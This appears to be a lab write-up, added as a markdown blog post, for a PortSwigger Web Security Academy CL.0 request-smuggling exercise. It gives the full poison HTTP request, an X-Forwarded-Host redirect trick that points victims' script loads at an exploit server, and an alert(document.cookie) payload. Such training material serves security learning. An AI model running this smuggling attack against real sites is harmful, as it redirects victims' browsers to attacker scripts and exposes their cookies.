@@ -1,0 +1,66 @@
+---
+title: "Day 9: CL.0 request smuggling"
+description: "12 Days of Swigmas Day 9: CL.0 desync on a static CSS endpoint, poisoned through the /scripts redirect with X-Forwarded-Host, fires alert(document.cookie) in the victim browser."
+date: "2026-12-24"
+published: true
+---
+
+# Day 9: CL.0 request smuggling
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+This lab demonstrates the cl-0-desync-exploitation skill. The objective is to run `alert(document.cookie)` in the victim's browser.
+
+`POST /resources/css/labsBlog.css` is vulnerable to CL.0 request smuggling: the back-end ignores `Content-Length` on this static endpoint and responds without consuming the request body. The target home page loads `/resources/js/analyticsFetcher.js`, which after 5 seconds injects a script for `/resources/js/analytics.js?uid=...`. The victim visits the home page every ~10 seconds.
+
+Three details made the exploit work:
+
+1. `/scripts` is the server-level redirect endpoint (`GET /scripts` returns `302` to `/scripts/`), replacing the `/resources` redirect from the original H2.CL lab.
+2. The back-end rejects a smuggled `Host: exploit-server` with `421 Invalid host`, but `/scripts` honours `X-Forwarded-Host` when building its `Location` header.
+3. The smuggled request must use an unterminated header (`Foo: x`), so the victim's request line and `Host` header complete it without a duplicate-`Host` error.
+
+## Exploit server
+
+File: `/scripts/`
+
+Head: `Content-Type: application/javascript`
+
+Body:
+
+```js
+alert(document.cookie)
+```
+
+## Poison request
+
+Repeat until solved:
+
+```http
+POST /resources/css/labsBlog.css HTTP/1.1
+Host: <LAB-ID>.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: <len(prefix)>
+Connection: keep-alive
+
+GET /scripts HTTP/1.1
+X-Forwarded-Host: <EXPLOIT-SERVER-ID>.exploit-server.net
+Foo: x
+```
+
+When the victim's browser requests `/resources/js/analytics.js?uid=...`, its request line is appended to the open `Foo` header and its `Host` header completes the smuggled request:
+
+```http
+GET /scripts HTTP/1.1
+X-Forwarded-Host: <EXPLOIT-SERVER-ID>.exploit-server.net
+Foo: xGET /resources/js/analytics.js?uid=... HTTP/1.1
+Host: <LAB-ID>.web-security-academy.net
+```
+
+The back-end responds with:
+
+```http
+302 Found
+Location: https://<EXPLOIT-SERVER-ID>.exploit-server.net/scripts/
+```
+
+The victim's browser follows the redirect, loads `alert(document.cookie)` from the exploit server as the script response, and executes it. About 10 poison requests were enough. The exploit server log confirmed `GET /scripts/` from the victim Chrome user-agent, and the lab showed Solved.
